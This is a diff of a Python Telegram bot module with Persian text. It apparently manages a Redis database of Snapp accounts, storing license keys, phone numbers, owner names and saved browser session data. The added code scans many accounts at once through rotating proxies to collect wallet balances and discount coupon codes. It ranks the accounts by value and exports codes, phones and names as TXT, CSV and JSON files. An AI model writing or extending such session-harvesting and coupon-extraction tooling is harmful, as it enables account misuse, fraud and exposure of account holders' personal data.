-    """فرمت‌بندی گزارش کامل کوپن‌ها، امتیاز و اعتبار یک لایسنس برای نمایش در تلگرام."""
     lic = record.get("license_key", "-")
     phone = record.get("phone_number", "نامشخص")
     pname = record.get("partner_name", "نامشخص")
@@ -664,6 +1016,7 @@ def format_single_account_rewards_text(record: dict) -> str:
 
     fullname = rw.get("fullname") or "نامشخص"
     status_text = rw.get("status_text") or "بررسی نشده"
+    proxy_used = rw.get("proxy_used") or "مستقیم"
     credit_disp = rw.get("credit_display") or "۰ ریال"
     is_pro = "🌟 فعال" + (f" (تا {rw.get('pro_expire_date')})" if rw.get("pro_expire_date") else "") if rw.get("is_pro") else "ندارد"
     snapp_pay = "✅ فعال" if rw.get("snapp_pay_registered") else ("🟡 واجد شرایط" if rw.get("snapp_pay_eligible") else "غیرفعال")
@@ -681,20 +1034,21 @@ def format_single_account_rewards_text(record: dict) -> str:
 
     lines = [
         "━━━━━━━━━━━━━━━━━━━━━━",
-        "🎁 *گزارش امتیاز، کیف‌پول و کوپن‌های تخفیف اسنپ*",
+        "🎁 <b>گزارش امتیاز، کیف‌پول و کوپن‌های تخفیف اسنپ</b>",
         "━━━━━━━━━━━━━━━━━━━━━━",
-        f"🔑 لایسنس: `{lic}`",
-        f"📱 شماره: `{phone}`",
-        f"👤 نام صاحب حساب: `{fullname}`",
-        f"📡 وضعیت نشست: *{status_text}*",
-        f"💰 موجودی کیف‌پول: `{credit_disp}`",
-        f"👑 اشتراک اسنپ‌پرو: `{is_pro}`",
-        f"💳 سرویس اعتباری اسنپ‌پی: `{snapp_pay}`",
-        f"⭐️ اسنپ‌کلاب / امتیاز: `{pts_str}`",
-        f"🎫 مجموع کوپن‌های فعال: `{total_v}` عدد (دیده‌نشده: `{unseen_v}`)",
-        f"   ├ 🚕 سفر و باکس: `{cab_v}` | 🍔 غذا: `{food_v}` | 🛍 فروشگاه: `{shop_v}`",
-        f"   └ 🏆 جوایز اسنپ‌کلاب: `{club_v_cnt}`",
-        f"🕒 آخرین استعلام: `{checked_at}`",
+        f"🔑 لایسنس: <code>{esc(lic)}</code>",
+        f"📱 شماره: <code>{esc(phone)}</code>",
+        f"👤 نام صاحب حساب: <code>{esc(fullname)}</code>",
+        f"📡 وضعیت نشست: <b>{esc(status_text)}</b>",
+        f"🛡 پروکسی استفاده‌شده: <code>{esc(proxy_used)}</code>",
+        f"💰 موجودی کیف‌پول: <code>{esc(credit_disp)}</code>",
+        f"👑 اشتراک اسنپ‌پرو: <code>{esc(is_pro)}</code>",
+        f"💳 سرویس اسنپ‌پی: <code>{esc(snapp_pay)}</code>",
+        f"⭐️ اسنپ‌کلاب / امتیاز: <code>{esc(pts_str)}</code>",
+        f"🎫 مجموع کوپن‌های فعال: <code>{total_v}</code> عدد (دیده‌نشده: <code>{unseen_v}</code>)",
+        f"   ├ 🚕 سفر و باکس: <code>{cab_v}</code> | 🍔 غذا: <code>{food_v}</code> | 🛍 فروشگاه: <code>{shop_v}</code>",
+        f"   └ 🏆 جوایز اسنپ‌کلاب: <code>{club_v_cnt}</code>",
+        f"🕒 آخرین استعلام: <code>{esc(checked_at)}</code>",
         "━━━━━━━━━━━━━━━━━━━━━━",
     ]
 
@@ -702,27 +1056,36 @@ def format_single_account_rewards_text(record: dict) -> str:
     if not vouchers:
         lines.append("📭 هیچ کوپن تخفیف فعالی در این حساب یافت نشد.")
     else:
-        lines.append(f"📋 *لیست کوپن‌های تخفیف فعال ({len(vouchers)} مورد):*\n")
+        lines.append(f"📋 <b>لیست کوپن‌های تخفیف فعال ({len(vouchers)} مورد):</b>\n")
         for idx, v in enumerate(vouchers[:15], start=1):
             v_title = v.get("title", "کوپن تخفیف")
             v_code = v.get("promotion_code") or "خودکار"
             v_venture = v.get("venture_title", "اسنپ")
             v_exp = v.get("expiry_text", "-")
             v_uses = f"{v.get('remain_use_times', 1)} بار"
-            v_price = int(v.get("discount_price") or 0)
+            v_price = safe_int(v.get("discount_price"), 0)
             price_tag = f" | سقف: {v_price:,} ت" if v_price > 0 else ""
-            club_tag = " 🏆[اسنپ‌کلاب]" if v.get("is_club") else (" 🚕[سفر]" if v.get("is_cab") else "")
+            if v.get("is_club"):
+                cat_tag = " 🏆[اسنپ‌کلاب]"
+            elif v.get("is_cab"):
+                cat_tag = " 🚕[سفر]"
+            elif v.get("is_food"):
+                cat_tag = " 🍔[غذا]"
+            elif v.get("is_shop"):
+                cat_tag = " 🛍[فروشگاه]"
+            else:
+                cat_tag = ""
             new_tag = " 🆕" if v.get("is_new") else ""
 
             lines.append(
-                f"{idx}. 🏷 *{v_venture}*{club_tag}{new_tag}\n"
-                f"   📝 {v_title}\n"
-                f"   🎟 کد: `{v_code}`{price_tag} | 🔄 `{v_uses}` | ⏳ {v_exp}"
+                f"{idx}. 🏷 <b>{esc(v_venture)}</b>{cat_tag}{new_tag}\n"
+                f"   📝 {esc(v_title)}\n"
+                f"   🎟 کد: <code>{esc(v_code)}</code>{price_tag} | 🔄 <code>{esc(v_uses)}</code> | ⏳ {esc(v_exp)}"
             )
         if len(vouchers) > 15:
-            lines.append(f"\n_... و {len(vouchers) - 15} کوپن دیگر (در فایل گزارش کامل قابل مشاهده است)._")
+            lines.append(f"\n<i>... و {len(vouchers) - 15} کوپن دیگر (در فایل گزارش کامل قابل مشاهده است).</i>")
 
-    lines.append(f"\n👤 ثبت‌کننده: `{pname}` | 📅 ثبت: `{created}`")
+    lines.append(f"\n👤 ثبت‌کننده: <code>{esc(pname)}</code> | 📅 ثبت: <code>{esc(created)}</code>")
     return "\n".join(lines)
 
 
@@ -741,8 +1104,7 @@ def fetch_all_snapp_records() -> list:
             if not raw:
                 continue
             try:
-                item = json.loads(raw)
-                records.append(item)
+                records.append(json.loads(raw))
             except Exception:
                 continue
     except Exception as e:
@@ -752,15 +1114,60 @@ def fetch_all_snapp_records() -> list:
     return records
 
 
-async def scan_all_database_rewards(records: list) -> list:
-    """اسکن همزمان (با محدودیت همزمانی ۵ درخواست) تمامی لایسنس‌های موجود در دیتابیس ردیس."""
+def resolve_records_by_queries(queries: list, all_records: list = None):
+    """تطبیق لیست لایسنس یا شماره با رکوردهای دیتابیس."""
+    if all_records is None:
+        all_records = fetch_all_snapp_records()
+
+    by_lic = {}
+    by_phone = {}
+    for r in all_records:
+        lk = (r.get("license_key") or "").strip().lower()
+        if lk:
+            by_lic[lk] = r
+        ph = normalize_iran_phone(r.get("phone_number", ""))
+        if ph:
+            by_phone.setdefault(ph, []).append(r)
+
+    matched = []
+    seen_lics = set()
+    not_found = []
+
+    for q in queries:
+        ql = q.strip().lower()
+        if ql in by_lic:
+            rec = by_lic[ql]
+            if rec.get("license_key") not in seen_lics:
+                seen_lics.add(rec.get("license_key"))
+                matched.append(rec)
+            continue
+        nq = normalize_iran_phone(q)
+        if nq and nq in by_phone:
+            for rec in by_phone[nq]:
+                if rec.get("license_key") not in seen_lics:
+                    seen_lics.add(rec.get("license_key"))
+                    matched.append(rec)
+            continue
+        not_found.append(q)
+
+    return matched, not_found
+
+
+async def scan_records_rewards(records: list, progress_cb=None) -> list:
+    """اسکن همزمان با تنظیمات پروکسی و همزمانی ردیس + گزارش پیشرفت."""
     db = get_redis()
-    sem = asyncio.Semaphore(5)
+    proxy_cfg = get_proxy_config()
+    concurrency = safe_int(proxy_cfg.get("concurrency"), 5)
+    sem = asyncio.Semaphore(concurrency)
+    total = len(records)
+    done_count = 0
+    done_lock = asyncio.Lock()
 
     async def _worker(rec: dict):
+        nonlocal done_count
         async with sem:
             storage_str = rec.get("local_storage", "{}")
-            rw = await inspect_snapp_account_rewards(storage_str)
+            rw = await inspect_snapp_account_rewards(storage_str, proxy_cfg=proxy_cfg)
             rec["rewards"] = rw
             if rw.get("cellphone") and rec.get("phone_number") in ("", "unknown", "نامشخص", None):
                 rec["phone_number"] = rw["cellphone"]
@@ -770,92 +1177,403 @@ async def scan_all_database_rewards(records: list) -> list:
                     db.set(f"{REDIS_PREFIX}{lic_key}", json.dumps(rec, ensure_ascii=False))
                 except Exception as e:
                     logger.error(f"Error updating rewards in Redis for {lic_key}: {e}")
+            async with done_lock:
+                done_count += 1
+                cur = done_count
+            if progress_cb and (cur == total or cur == 1 or cur % max(1, total // 6) == 0):
+                try:
+                    await progress_cb(cur, total, rec)
+                except Exception:
+                    pass
             return rec
 
     tasks = [_worker(r) for r in records]
-    return await asyncio.gather(*tasks)
+    results = await asyncio.gather(*tasks)
+    return sort_records_by_rewards(list(results))
 
 
-def build_rewards_txt_report(records: list, only_cab: bool = False) -> str:
-    """تولید گزارش متنی جامع از امتیازها، اعتبار کیف‌پول و کوپن‌های تخفیف تمام اکانت‌های دیتابیس."""
-    now_str = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    filtered = []
-    for r in records:
-        rw = r.get("rewards") or {}
-        if only_cab:
-            if rw.get("cab_vouchers_count", 0) > 0:
-                filtered.append(r)
-        else:
-            filtered.append(r)
+# ======================== ذخیره و بازیابی آخرین بررسی لیست/فایل ========================
+def save_last_batch(user_id: int, license_keys: list, not_found: list):
+    db = get_redis()
+    if not db:
+        return
+    payload = {
+        "license_keys": license_keys,
+        "not_found": not_found,
+        "saved_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+    }
+    db.set(f"{LAST_BATCH_PREFIX}{user_id}", json.dumps(payload, ensure_ascii=False))
 
-    total_vouchers_all = sum((r.get("rewards") or {}).get("total_vouchers", 0) for r in filtered)
-    total_cab_all = sum((r.get("rewards") or {}).get("cab_vouchers_count", 0) for r in filtered)
-    pro_accounts = sum(1 for r in filtered if (r.get("rewards") or {}).get("is_pro"))
-    active_tokens = sum(1 for r in filtered if (r.get("rewards") or {}).get("token_valid"))
 
-    title_header = (
-        "گزارش اکانت‌های دارای کوپن تخفیف سفر/باکس اسنپ"
-        if only_cab
-        else "گزارش جامع امتیازات، کیف‌پول و کوپن‌های تخفیف دیتابیس اسنپ"
+def load_last_batch_records(user_id: int):
+    db = get_redis()
+    if not db:
+        return [], [], ""
+    raw = db.get(f"{LAST_BATCH_PREFIX}{user_id}")
+    if not raw:
+        return [], [], ""
+    try:
+        payload = json.loads(raw)
+        lics = payload.get("license_keys") or []
+        not_found = payload.get("not_found") or []
+        saved_at = payload.get("saved_at", "")
+        matched, _ = resolve_records_by_queries(lics)
+        return sort_records_by_rewards(matched), not_found, saved_at
+    except Exception:
+        return [], [], ""
+
+
+# ======================== سازنده گزارش‌های چندحالته و مرتب ========================
+def filter_records_by_mode(records: list, mode: str) -> list:
+    """
+    حالت‌های فیلتر گزارش:
+    - all: همه اکانت‌ها
+    - with_coupons: فقط اکانت‌های دارای حداقل یک کوپن
+    - cab: فقط اکانت‌های دارای کوپن سفر/باکس
+    - food_shop: فقط اکانت‌های دارای کوپن غذا یا فروشگاه
+    - club: فقط اکانت‌های دارای جایزه اسنپ‌کلاب
+    """
+    if mode == "cab":
+        return [r for r in records if (r.get("rewards") or {}).get("cab_vouchers_count", 0) > 0]
+    if mode == "with_coupons":
+        return [r for r in records if (r.get("rewards") or {}).get("total_vouchers", 0) > 0]
+    if mode == "food_shop":
+        return [
+            r for r in records
+            if ((r.get("rewards") or {}).get("food_vouchers_count", 0)
+                + (r.get("rewards") or {}).get("shop_vouchers_count", 0)) > 0
+        ]
+    if mode == "club":
+        return [r for r in records if (r.get("rewards") or {}).get("club_vouchers_count", 0) > 0]
+    return list(records)
+
+
+def filter_vouchers_by_mode(vouchers: list, mode: str) -> list:
+    if mode == "cab":
+        return [v for v in vouchers if v.get("is_cab")]
+    if mode == "food_shop":
+        return [v for v in vouchers if v.get("is_food") or v.get("is_shop")]
+    if mode == "club":
+        return [v for v in vouchers if v.get("is_club")]
+    return list(vouchers)
+
+
+def compute_rewards_summary(records: list) -> dict:
+    total = len(records)
+    scanned = sum(1 for r in records if r.get("rewards"))
+    valid_tokens = sum(1 for r in records if (r.get("rewards") or {}).get("token_valid"))
+    expired_tokens = sum(1 for r in records if (r.get("rewards") or {}).get("status_code") == "expired")
+    net_errors = sum(1 for r in records if (r.get("rewards") or {}).get("status_code") == "network_error")
+    no_tokens = sum(1 for r in records if (r.get("rewards") or {}).get("status_code") == "no_token")
+    with_any = sum(1 for r in records if (r.get("rewards") or {}).get("total_vouchers", 0) > 0)
+    with_cab = sum(1 for r in records if (r.get("rewards") or {}).get("cab_vouchers_count", 0) > 0)
+    with_food_shop = sum(
+        1 for r in records
+        if ((r.get("rewards") or {}).get("food_vouchers_count", 0)
+            + (r.get("rewards") or {}).get("shop_vouchers_count", 0)) > 0
     )
+    with_club = sum(1 for r in records if (r.get("rewards") or {}).get("club_vouchers_count", 0) > 0)
+    pro_users = sum(1 for r in records if (r.get("rewards") or {}).get("is_pro"))
+    total_vouchers = sum((r.get("rewards") or {}).get("total_vouchers", 0) for r in records)
+    total_cab = sum((r.get("rewards") or {}).get("cab_vouchers_count", 0) for r in records)
+    total_balance = sum((r.get("rewards") or {}).get("credit_toman", 0) for r in records)
+    empty_valid = max(0, valid_tokens - with_any)
+
+    return {
+        "total": total,
+        "scanned": scanned,
+        "valid_tokens": valid_tokens,
+        "expired_tokens": expired_tokens,
+        "net_errors": net_errors,
+        "no_tokens": no_tokens,
+        "with_any": with_any,
+        "with_cab": with_cab,
+        "with_food_shop": with_food_shop,
+        "with_club": with_club,
+        "empty_valid": empty_valid,
+        "pro_users": pro_users,
+        "total_vouchers": total_vouchers,
+        "total_cab": total_cab,
+        "total_balance": total_balance,
+    }
+
+
+def build_rewards_txt_report(records: list, mode: str = "all", title_prefix: str = "", not_found: list = None) -> str:
+    now_str = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    filtered = sort_records_by_rewards(filter_records_by_mode(records, mode))
+    stats = compute_rewards_summary(records)
+
+    mode_titles = {
+        "all": "گزارش جامع امتیازات، کیف‌پول و کوپن‌های تخفیف اسنپ",
+        "with_coupons": "گزارش مرتب‌شده اکانت‌های دارای کوپن تخفیف (همه دسته‌ها)",
+        "cab": "گزارش ویژه اکانت‌های دارای تخفیف سفر / باکس / بایک اسنپ",
+        "food_shop": "گزارش ویژه اکانت‌های دارای تخفیف غذا و فروشگاه اسنپ",
+        "club": "گزارش ویژه اکانت‌های دارای جایزه اسنپ‌کلاب",
+    }
+    header = (f"{title_prefix} - " if title_prefix else "") + mode_titles.get(mode, mode_titles["all"])
 
     lines = [
         "======================================================================",
-        f"   {title_header}",
+        f"   {header}",
         f"   تاریخ گزارش: {now_str}",
-        f"   تعداد اکانت‌ها: {len(filtered)} | نشست‌های فعال: {active_tokens} | اسنپ‌پرو: {pro_accounts}",
-        f"   مجموع کل کوپن‌ها: {total_vouchers_all} عدد (کوپن‌های سفر/باکس: {total_cab_all} عدد)",
+        f"   تعداد کل بررسی‌شده: {stats['total']} | خروجی این فیلتر: {len(filtered)}",
+        f"   نشست معتبر: {stats['valid_tokens']} | منقضی: {stats['expired_tokens']} | خطای شبکه/پروکسی: {stats['net_errors']}",
+        f"   دارای کوپن: {stats['with_any']} | سفر/باکس: {stats['with_cab']} | غذا/فروشگاه: {stats['with_food_shop']} | اسنپ‌پرو: {stats['pro_users']}",
+        f"   مجموع کوپن‌های کشف‌شده: {stats['total_vouchers']} (سفر: {stats['total_cab']})",
+        f"   مجموع موجودی کیف‌پول: {stats['total_balance']:,} تومان",
         "======================================================================\n",
     ]
 
-    for idx, r in enumerate(filtered, start=1):
-        lic = r.get("license_key", "-")
-        phone = r.get("phone_number", "نامشخص")
-        pname = r.get("partner_name", "-")
-        rw = r.get("rewards") or {}
-        fullname = rw.get("fullname", "نامشخص")
-        status_txt = rw.get("status_text", "بررسی نشده")
-        credit_disp = rw.get("credit_display", "۰ ریال")
-        is_pro = "بله" if rw.get("is_pro") else "خیر"
-        snapp_pay = "فعال" if rw.get("snapp_pay_registered") else "غیرفعال"
-        dist_km = rw.get("total_distance_km", 0)
-        pts = rw.get("club_points")
-        pts_txt = f"{pts:,}" if pts is not None else f"جوایز کلاب: {rw.get('club_vouchers_count', 0)} | مسافت: {dist_km}km"
-        vouchers = rw.get("vouchers") or []
+    if not filtered:
+        lines.append("هیچ اکانتی مطابق با این فیلتر یافت نشد.")
+    else:
+        for idx, r in enumerate(filtered, start=1):
+            lic = r.get("license_key", "-")
+            phone = r.get("phone_number", "نامشخص")
+            pname = r.get("partner_name", "-")
+            rw = r.get("rewards") or {}
+            fullname = rw.get("fullname", "نامشخص")
+            status_txt = rw.get("status_text", "بررسی نشده")
+            credit_disp = rw.get("credit_display", "۰ ریال")
+            is_pro = "بله" if rw.get("is_pro") else "خیر"
+            snapp_pay = "فعال" if rw.get("snapp_pay_registered") else "غیرفعال"
+            proxy_used = rw.get("proxy_used", "مستقیم")
+            vouchers = filter_vouchers_by_mode(rw.get("vouchers") or [], mode)
 
-        lines.append(f"[{idx}] لایسنس: {lic} | شماره: {phone} | نام: {fullname}")
-        lines.append(f"    وضعیت: {status_txt} | موجودی: {credit_disp} | اسنپ‌پرو: {is_pro} | اسنپ‌پی: {snapp_pay}")
-        lines.append(f"    امتیاز/کلاب: {pts_txt} | کل کوپن‌ها: {len(vouchers)} (سفر/باکس: {rw.get('cab_vouchers_count', 0)}) | سازنده: {pname}")
+            lines.append(f"[{idx}] لایسنس: {lic} | شماره: {phone} | نام: {fullname}")
+            lines.append(f"    وضعیت: {status_txt} | پروکسی: {proxy_used}")
+            lines.append(
+                f"    موجودی: {credit_disp} | اسنپ‌پرو: {is_pro} | اسنپ‌پی: {snapp_pay} | "
+                f"کوپن: {rw.get('total_vouchers', 0)} (سفر: {rw.get('cab_vouchers_count', 0)}) | سازنده: {pname}"
+            )
+            if vouchers:
+                lines.append("    --- کوپن‌ها ---")
+                for v_idx, v in enumerate(vouchers, start=1):
+                    v_venture = v.get("venture_title", "اسنپ")
+                    v_title = v.get("title", "")
+                    v_code = v.get("promotion_code") or "خودکار"
+                    v_price = safe_int(v.get("discount_price"), 0)
+                    v_uses = v.get("remain_use_times", 1)
+                    v_exp = v.get("expiry_text", "-")
+                    tags = []
+                    if v.get("is_cab"):
+                        tags.append("سفر")
+                    if v.get("is_food"):
+                        tags.append("غذا")
+                    if v.get("is_shop"):
+                        tags.append("فروشگاه")
+                    if v.get("is_club"):
+                        tags.append("اسنپ‌کلاب")
+                    tag_str = f" [{'/'.join(tags)}]" if tags else ""
+                    lines.append(
+                        f"      {v_idx}) [{v_venture}]{tag_str} {v_title}\n"
+                        f"         کد: {v_code} | سقف: {v_price:,} | دفعات: {v_uses} | مهلت: {v_exp}"
+                    )
+            else:
+                lines.append("    --- فاقد کوپن تخفیف فعال ---")
+            lines.append("-" * 70)
 
-        if vouchers:
-            lines.append("    --- لیست کوپن‌های تخفیف ---")
-            for v_idx, v in enumerate(vouchers, start=1):
-                if only_cab and not v.get("is_cab"):
-                    continue
-                v_venture = v.get("venture_title", "اسنپ")
-                v_title = v.get("title", "")
-                v_code = v.get("promotion_code") or "خودکار"
-                v_price = int(v.get("discount_price") or 0)
-                v_uses = v.get("remain_use_times", 1)
-                v_exp = v.get("expiry_text", "-")
-                club_badge = " [اسنپ‌کلاب]" if v.get("is_club") else ""
-                cab_badge = " [سفر/باکس]" if v.get("is_cab") else ""
-                lines.append(
-                    f"      {v_idx}) [{v_venture}]{cab_badge}{club_badge} {v_title}\n"
-                    f"         کد تخفیف: {v_code} | سقف تخفیف: {v_price:,} | دفعات مجاز: {v_uses} | مهلت: {v_exp}"
-                )
-        else:
-            lines.append("    --- فاقد کوپن تخفیف فعال ---")
-        lines.append("-" * 70)
+    if not_found:
+        lines.append("\n======================================================================")
+        lines.append(f"   موارد یافت‌نشده در دیتابیس ({len(not_found)} مورد):")
+        lines.append("======================================================================")
+        for nf in not_found:
+            lines.append(f"  - {nf}")
 
     return "\n".join(lines)
 
 
-# ======================== کیبوردها و هندلرهای ربات تلگرام ========================
+def build_rewards_csv_bytes(records: list, mode: str = "all") -> bytes:
+    filtered = sort_records_by_rewards(filter_records_by_mode(records, mode))
+    output = io.StringIO()
+    writer = csv.writer(output)
+    writer.writerow([
+        "ردیف",
+        "کلید لایسنس",
+        "شماره موبایل",
+        "نام صاحب حساب",
+        "وضعیت توکن",
+        "پروکسی",
+        "موجودی کیف‌پول (تومان)",
+        "اشتراک اسنپ‌پرو",
+        "اسنپ‌پی",
+        "امتیاز کلاب / مسافت (km)",
+        "کل کوپن‌های فعال",
+        "کوپن سفر/باکس",
+        "بیشترین سقف سفر",
+        "کوپن غذا",
+        "کوپن فروشگاه",
+        "جایزه اسنپ‌کلاب",
+        "کوپن دیده‌نشده",
+        "جزئیات و کدهای تخفیف",
+        "سازنده (همکار)",
+        "زمان آخرین بررسی",
+    ])
+    for idx, r in enumerate(filtered, start=1):
+        rw = r.get("rewards") or {}
+        v_list = filter_vouchers_by_mode(rw.get("vouchers") or [], mode)
+        v_summaries = []
+        for v in v_list:
+            v_code = v.get("promotion_code") or "خودکار"
+            v_summaries.append(f"[{v.get('venture_title')}: {v.get('title')} (کد: {v_code} | {v.get('expiry_text')})]")
+
+        pts_val = rw.get("club_points")
+        pts_col = f"{pts_val} امتیاز" if pts_val is not None else f"{rw.get('total_distance_km', 0)} km"
+
+        writer.writerow([
+            idx,
+            r.get("license_key", ""),
+            r.get("phone_number", "نامشخص"),
+            rw.get("fullname", "نامشخص"),
+            rw.get("status_text", "بررسی نشده"),
+            rw.get("proxy_used", "مستقیم"),
+            rw.get("credit_toman", 0),
+            "فعال" if rw.get("is_pro") else "ندارد",
+            "فعال" if rw.get("snapp_pay_registered") else "غیرفعال",
+            pts_col,
+            rw.get("total_vouchers", 0),
+            rw.get("cab_vouchers_count", 0),
+            rw.get("max_cab_discount", 0),
+            rw.get("food_vouchers_count", 0),
+            rw.get("shop_vouchers_count", 0),
+            rw.get("club_vouchers_count", 0),
+            rw.get("unseen_vouchers_count", 0),
+            " | ".join(v_summaries) if v_summaries else "بدون کوپن",
+            r.get("partner_name", "-"),
+            rw.get("checked_at", "-"),
+        ])
+    return output.getvalue().encode("utf-8-sig")
+
+
+def build_rewards_json_bytes(records: list, mode: str = "all", not_found: list = None) -> bytes:
+    filtered = sort_records_by_rewards(filter_records_by_mode(records, mode))
+    export_items = []
+    for r in filtered:
+        rw = r.get("rewards") or {}
+        export_items.append({
+            "license_key": r.get("license_key", ""),
+            "phone_number": r.get("phone_number", "نامشخص"),
+            "partner_name": r.get("partner_name", "-"),
+            "created_at": r.get("created_at", ""),
+            "rewards": {
+                **{k: v for k, v in rw.items() if k != "vouchers"},
+                "vouchers": filter_vouchers_by_mode(rw.get("vouchers") or [], mode),
+            },
+        })
+    payload = {
+        "generated_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+        "mode": mode,
+        "summary": compute_rewards_summary(records),
+        "accounts": export_items,
+        "not_found": not_found or [],
+    }
+    return json.dumps(payload, ensure_ascii=False, indent=2).encode("utf-8")
+
+
+def build_license_keys_txt(records: list, mode: str = "with_coupons") -> str:
+    filtered = sort_records_by_rewards(filter_records_by_mode(records, mode))
+    return "\n".join(r.get("license_key", "") for r in filtered if r.get("license_key"))
+
+
+def build_summary_html(records: list, heading: str, not_found: list = None) -> str:
+    stats = compute_rewards_summary(records)
+    proxy_cfg = get_proxy_config()
+    p_badge = (
+        f"🟢 فعال ({'چرخشی' if proxy_cfg.get('mode') == 'rotate' else 'تک'} | {len(proxy_cfg.get('proxies', []))} پروکسی)"
+        if proxy_cfg.get("enabled") else "⚪️ خاموش (اتصال مستقیم)"
+    )
+
+    lines = [
+        "━━━━━━━━━━━━━━━━━━━━━━",
+        f"🎁 <b>{esc(heading)}</b>",
+        "━━━━━━━━━━━━━━━━━━━━━━",
+        f"🛡 وضعیت پروکسی: <b>{esc(p_badge)}</b>",
+        f"🗂 تعداد کل: <code>{stats['total']}</code> (بررسی‌شده: <code>{stats['scanned']}</code>)",
+        f"🟢 معتبر: <code>{stats['valid_tokens']}</code> | 🔴 منقضی: <code>{stats['expired_tokens']}</code> | ⚠️ خطای شبکه: <code>{stats['net_errors']}</code>",
+        f"👑 اسنپ‌پرو: <code>{stats['pro_users']}</code> | 💰 مجموع کیف‌پول: <code>{stats['total_balance']:,} تومان</code>",
+        "──────────────────────",
+        f"🎫 دارای کوپن تخفیف: <code>{stats['with_any']}</code> اکانت",
+        f"🚕 تخفیف سفر/باکس: <code>{stats['with_cab']}</code> اکانت",
+        f"🍔🛍 تخفیف غذا/فروشگاه: <code>{stats['with_food_shop']}</code> اکانت",
+        f"🏆 جوایز اسنپ‌کلاب: <code>{stats['with_club']}</code> اکانت",
+        f"📭 معتبر بدون کوپن: <code>{stats['empty_valid']}</code> اکانت",
+        f"🔢 مجموع کل کوپن‌ها: <code>{stats['total_vouchers']}</code> عدد (سفر: <code>{stats['total_cab']}</code>)",
+    ]
+    if not_found:
+        lines.append(f"❓ یافت‌نشده در دیتابیس: <code>{len(not_found)}</code> مورد")
+
+    top_accounts = sort_records_by_rewards([r for r in records if (r.get("rewards") or {}).get("total_vouchers", 0) > 0])[:8]
+    if top_accounts:
+        lines.append("\n🔥 <b>برترین اکانت‌های دارای تخفیف:</b>")
+        for idx, r in enumerate(top_accounts, start=1):
+            rw = r.get("rewards") or {}
+            lic = r.get("license_key", "-")
+            ph = r.get("phone_number", "نامشخص")
+            tot_v = rw.get("total_vouchers", 0)
+            cab_v = rw.get("cab_vouchers_count", 0)
+            pro_tag = "👑" if rw.get("is_pro") else ""
+            lines.append(
+                f"{idx}. {pro_tag}<code>{esc(ph)}</code> ➔ <code>{esc(lic)}</code>\n"
+                f"   └ 🎫 <code>{tot_v}</code> (🚕 <code>{cab_v}</code>) | 💰 <code>{rw.get('credit_toman', 0):,} ت</code>"
+            )
+
+    return "\n".join(lines)
+
+
+def build_inline_coupon_list_html(records: list, mode: str = "with_coupons", limit: int = 15) -> str:
+    filtered = sort_records_by_rewards(filter_records_by_mode(records, mode))
+    mode_lbl = {
+        "with_coupons": "اکانت‌های دارای کوپن تخفیف",
+        "cab": "اکانت‌های دارای تخفیف سفر/باکس",
+        "food_shop": "اکانت‌های دارای تخفیف غذا و فروشگاه",
+        "club": "اکانت‌های دارای جایزه اسنپ‌کلاب",
+    }.get(mode, "اکانت‌ها")
+
+    lines = [
+        "━━━━━━━━━━━━━━━━━━━━━━",
+        f"🎫 <b>{esc(mode_lbl)} ({len(filtered)} از {len(records)} اکانت)</b>",
+        "━━━━━━━━━━━━━━━━━━━━━━\n",
+    ]
+    if not filtered:
+        lines.append("📭 هیچ اکانتی با این فیلتر یافت نشد.")
+        return "\n".join(lines)
+
+    for idx, r in enumerate(filtered[:limit], start=1):
+        lic = r.get("license_key", "-")
+        phone = r.get("phone_number", "نامشخص")
+        rw = r.get("rewards") or {}
+        fname = rw.get("fullname", "نامشخص")
+        tot_v = rw.get("total_vouchers", 0)
+        cab_v = rw.get("cab_vouchers_count", 0)
+        club_v = rw.get("club_vouchers_count", 0)
+        cred = rw.get("credit_toman", 0)
+        pro_badge = "👑پرو | " if rw.get("is_pro") else ""
+
+        v_list = filter_vouchers_by_mode(rw.get("vouchers") or [], mode)[:3]
+        top_titles = [
+            f"{esc(v.get('venture_title', ''))}(<code>{esc(v.get('promotion_code') or 'خودکار')}</code>)"
+            for v in v_list
+        ]
+        v_preview = " ، ".join(top_titles) if top_titles else "-"
+        lines.append(
+            f"{idx}. 📱 <code>{esc(phone)}</code> ({esc(fname)}) ➔ <code>{esc(lic)}</code>\n"
+            f"   ├ {pro_badge}💰 <code>{cred:,} ت</code> | 🎫 کل: <code>{tot_v}</code> (🚕 <code>{cab_v}</code> | 🏆 <code>{club_v}</code>)\n"
+            f"   └ 🏷 {v_preview}\n"
+        )
+    if len(filtered) > limit:
+        lines.append(f"<i>💡 برای مشاهده تمام {len(filtered)} مورد، یکی از خروجی‌های TXT یا CSV را انتخاب کنید.</i>")
+    return "\n".join(lines)
+
+
+# ======================== کیبوردهای ربات ========================
 def kb_snapp_admin() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [
-            InlineKeyboardButton("🎁 بررسی امتیاز و کوپن‌های دیتابیس", callback_data="snapp_rewards_menu"),
+            InlineKeyboardButton("🔎 بررسی لیست یا فایل لایسنس", callback_data="snapp_batch_prompt"),
+        ],
+        [
+            InlineKeyboardButton("🎁 مرکز چکر تخفیف و امتیاز دیتابیس", callback_data="snapp_rewards_menu"),
+            InlineKeyboardButton("🛡 تنظیمات پروکسی", callback_data="snapp_proxy_menu"),
         ],
         [
             InlineKeyboardButton("📊 آمار و وضعیت دیتابیس", callback_data="snapp_stats"),
@@ -867,35 +1585,102 @@ def kb_snapp_admin() -> InlineKeyboardMarkup:
         ],
         [
             InlineKeyboardButton("📊 خروجی اکسل کامل (CSV)", callback_data="snapp_export_csv"),
-            InlineKeyboardButton("📦 بکاپ کامل LocalStorage (JSON)", callback_data="snapp_export_json"),
+            InlineKeyboardButton("📦 بکاپ کامل (JSON)", callback_data="snapp_export_json"),
         ],
         [
-            InlineKeyboardButton("🔑 خروجی فقط لایسنس‌ها", callback_data="snapp_export_keys"),
-            InlineKeyboardButton("📱 خروجی فقط شماره‌ها", callback_data="snapp_export_phones"),
+            InlineKeyboardButton("🔑 فقط لایسنس‌ها", callback_data="snapp_export_keys"),
+            InlineKeyboardButton("📱 فقط شماره‌ها", callback_data="snapp_export_phones"),
         ],
         [
-            InlineKeyboardButton("🔍 راهنمای دستورات و سهمیه", callback_data="snapp_help"),
-            InlineKeyboardButton("🗑 پاک‌سازی کل دیتابیس", callback_data="snapp_clear_confirm"),
+            InlineKeyboardButton("🔍 راهنمای دستورات", callback_data="snapp_help"),
+            InlineKeyboardButton("🗑 پاک‌سازی دیتابیس", callback_data="snapp_clear_confirm"),
         ],
